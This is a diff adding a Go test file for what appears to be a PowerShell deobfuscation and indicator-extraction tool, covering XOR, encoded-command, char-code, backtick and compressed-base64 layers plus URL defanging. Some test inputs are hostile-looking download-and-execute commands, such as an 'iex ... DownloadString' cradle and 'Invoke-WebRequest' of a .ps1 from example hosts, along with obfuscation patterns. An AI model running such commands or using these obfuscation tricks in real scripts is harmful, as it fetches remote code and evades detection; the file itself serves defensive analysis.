@@ -1,0 +1,236 @@
+package unmask
+
+import (
+	"bytes"
+	"compress/flate"
+	"compress/gzip"
+	"encoding/base64"
+	"fmt"
+	"strings"
+	"testing"
+	"unicode/utf16"
+)
+
+func xorScript(plain string, key byte) string {
+	var hex []string
+	for _, c := range []byte(plain) {
+		hex = append(hex, fmt.Sprintf("0x%02X", c^key))
+	}
+	return fmt.Sprintf("$b = %s; -join ($b | ForEach-Object { [char]($_ -bxor 0x%02X) })", strings.Join(hex, ","), key)
+}
+
+func encodedCommandScript(script string) string {
+	var raw []byte
+	for _, u := range utf16.Encode([]rune(script)) {
+		raw = append(raw, byte(u), byte(u>>8))
+	}
+	return "powershell.exe -NoProfile -NonInteractive -EncodedCommand " + base64.StdEncoding.EncodeToString(raw)
+}
+
+func last(r Result) string {
+	if len(r.Layers) == 0 {
+		return ""
+	}
+	return r.Layers[len(r.Layers)-1].Output
+}
+
+func hasIOC(r Result, kind, value string) bool {
+	for _, i := range r.IOCs {
+		if i.Kind == kind && i.Value == value {
+			return true
+		}
+	}
+	return false
+}
+
+func TestXorByteArray(t *testing.T) {
+	r := Run(xorScript("example.com", 0x5a), Options{})
+	if last(r) != "example.com" {
+		t.Fatalf("decoded %q, layers %+v", last(r), r.Layers)
+	}
+	if !strings.Contains(r.Layers[0].Technique, "xor 0x5a") {
+		t.Errorf("technique = %q", r.Layers[0].Technique)
+	}
+	if !hasIOC(r, "domain", "example.com") {
+		t.Errorf("IOCs = %+v", r.IOCs)
+	}
+}
+
+func TestEncodedCommand(t *testing.T) {
+	r := Run(encodedCommandScript("Invoke-WebRequest http://example.com/a.ps1"), Options{})
+	if last(r) != "Invoke-WebRequest http://example.com/a.ps1" {
+		t.Fatalf("decoded %q", last(r))
+	}
+	if !hasIOC(r, "url", "http://example.com/a.ps1") {
+		t.Errorf("IOCs = %+v", r.IOCs)
+	}
+}
+
+func TestNestedLayers(t *testing.T) {
+	r := Run(encodedCommandScript(xorScript("evil.example.com", 0x21)), Options{})
+	if len(r.Layers) != 2 {
+		t.Fatalf("%d layers, want 2: %+v", len(r.Layers), r.Layers)
+	}
+	if last(r) != "evil.example.com" || !hasIOC(r, "domain", "evil.example.com") {
+		t.Errorf("final=%q iocs=%+v", last(r), r.IOCs)
+	}
+}
+
+func TestMaxDepthStopsEarly(t *testing.T) {
+	r := Run(encodedCommandScript(xorScript("evil.example.com", 0x21)), Options{MaxDepth: 1})
+	if len(r.Layers) != 1 {
+		t.Fatalf("%d layers, want 1", len(r.Layers))
+	}
+}
+
+func TestCharCodesAndConcat(t *testing.T) {
+	var parts []string
+	for _, c := range "http://example.com/x" {
+		parts = append(parts, fmt.Sprintf("[char]%d", c))
+	}
+	r := Run(strings.Join(parts, "+"), Options{})
+	if !hasIOC(r, "url", "http://example.com/x") {
+		t.Fatalf("layers %+v iocs %+v", r.Layers, r.IOCs)
+	}
+
+	r = Run(`$u = 'ht'+'tp://exa'+'mple.com'+'/p'`, Options{})
+	if !strings.Contains(last(r), "'http://example.com/p'") {
+		t.Errorf("concat result %q", last(r))
+	}
+
+	r = Run(`$u = "ht"+"tps://example.com"`, Options{})
+	if !strings.Contains(last(r), `"https://example.com"`) {
+		t.Errorf("double-quoted concat result %q", last(r))
+	}
+}
+
+func TestHexCharCodes(t *testing.T) {
+	r := Run("[char]0x68+[char]0x69", Options{})
+	if last(r) != "'hi'" {
+		t.Errorf("got %q", last(r))
+	}
+}
+
+func TestBackticks(t *testing.T) {
+	r := Run("I`nvoke-`Expression $x", Options{})
+	if last(r) != "Invoke-Expression $x" {
+		t.Errorf("got %q", last(r))
+	}
+	if got := stripBackticks(`"line` + "`" + `nbreak" + 'keep` + "`" + `i'`); got != `"line`+"`"+`nbreak" + 'keep`+"`"+`i'` {
+		t.Errorf("quoted backticks were touched: %q", got)
+	}
+	if got := stripBackticks("a`ib"); got != "aib" {
+		t.Errorf("unquoted backtick kept: %q", got)
+	}
+}
+
+func TestBase64LiteralUTF8AndUTF16(t *testing.T) {
+	plain := "Write-Host http://example.com/p"
+	lit := base64.StdEncoding.EncodeToString([]byte(plain))
+	r := Run(fmt.Sprintf("[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('%s'))", lit), Options{})
+	if last(r) != plain {
+		t.Fatalf("utf-8 decode got %q", last(r))
+	}
+
+	var raw []byte
+	for _, u := range utf16.Encode([]rune(plain)) {
+		raw = append(raw, byte(u), byte(u>>8))
+	}
+	r = Run(fmt.Sprintf(`[Convert]::FromBase64String("%s")`, base64.StdEncoding.EncodeToString(raw)), Options{})
+	if last(r) != plain {
+		t.Fatalf("utf-16 decode got %q", last(r))
+	}
+}
+
+func TestBase64WithCompression(t *testing.T) {
+	plain := "iex (New-Object Net.WebClient).DownloadString('http://example.com/s')"
+	var fb bytes.Buffer
+	fw, _ := flate.NewWriter(&fb, flate.BestCompression)
+	_, _ = fw.Write([]byte(plain))
+	_ = fw.Close()
+	var gb bytes.Buffer
+	gw := gzip.NewWriter(&gb)
+	_, _ = gw.Write([]byte(plain))
+	_ = gw.Close()
+
+	for name, data := range map[string][]byte{"deflate": fb.Bytes(), "gzip": gb.Bytes()} {
+		script := fmt.Sprintf("[IO.Compression.DeflateStream]... FromBase64String('%s')", base64.StdEncoding.EncodeToString(data))
+		r := Run(script, Options{})
+		if last(r) != plain || !strings.Contains(r.Layers[0].Technique, name) {
+			t.Errorf("%s: got %q via %+v", name, last(r), r.Layers)
+		}
+	}
+}
+
+func TestNoFalsePositives(t *testing.T) {
+	inputs := map[string]string{
+		"plain command":      "Get-Process | Sort-Object CPU",
+		"execution policy":   "powershell -ExecutionPolicy RemoteSigned -File run.ps1",
+		"numbers no hint":    "$ports = 80,443,8080,8443",
+		"ip-like numbers":    "$v = 1,2,3,4,5,6",
+		"binary base64":      "[Convert]::FromBase64String('AAECAwQFBgcICQoLDA0ODw==')",
+		"empty":              "",
+		"unterminated quote": `'abc`,
+	}
+	for name, in := range inputs {
+		r := Run(in, Options{})
+		if len(r.Layers) != 0 {
+			t.Errorf("%s: unexpected layers %+v", name, r.Layers)
+		}
+	}
+}
+
+func TestIOCExtraction(t *testing.T) {
+	text := "connect 192.168.1.10 and 10.0.0.256 then https://Example.com/a?b=1. also [System.Net.Sockets.TcpClient] Microsoft.Win32 mail.example.org"
+	r := Run(text, Options{})
+	for kind, v := range map[string]string{
+		"ipv4":   "192.168.1.10",
+		"url":    "https://Example.com/a?b=1",
+		"domain": "mail.example.org",
+	} {
+		if !hasIOC(r, kind, v) {
+			t.Errorf("missing %s %s in %+v", kind, v, r.IOCs)
+		}
+	}
+	for _, bad := range []string{"10.0.0.256", "system.net.sockets", "microsoft.win32", "tcpclient"} {
+		for _, i := range r.IOCs {
+			if strings.EqualFold(i.Value, bad) {
+				t.Errorf("false IOC %+v", i)
+			}
+		}
+	}
+	for _, i := range r.IOCs {
+		if i.Kind == "domain" && i.Value == "example.com" {
+			t.Error("domain inside a URL was reported separately")
+		}
+	}
+}
+
+func TestDefang(t *testing.T) {
+	for in, want := range map[string]string{
+		"http://example.com/a": "hxxp://example[.]com/a",
+		"example.com":          "example[.]com",
+		"192.168.1.1":          "192[.]168[.]1[.]1",
+		"httpbin.org":          "httpbin[.]org",
+	} {
+		if got := Defang(in); got != want {
+			t.Errorf("Defang(%q) = %q, want %q", in, got, want)
+		}
+	}
+}
+
+func TestOutputCap(t *testing.T) {
+	r := Run(xorScript("example.com", 0x5a), Options{MaxOutput: 5})
+	if len(r.Layers) != 0 {
+		t.Errorf("layer exceeding MaxOutput was kept: %+v", r.Layers)
+	}
+}
+
+func TestRunDoesNotMutateOrExecute(t *testing.T) {
+	in := xorScript("example.com", 0x5a)
+	before := in
+	_ = Run(in, Options{})
+	if in != before {
+		t.Error("input changed")
+	}
+}
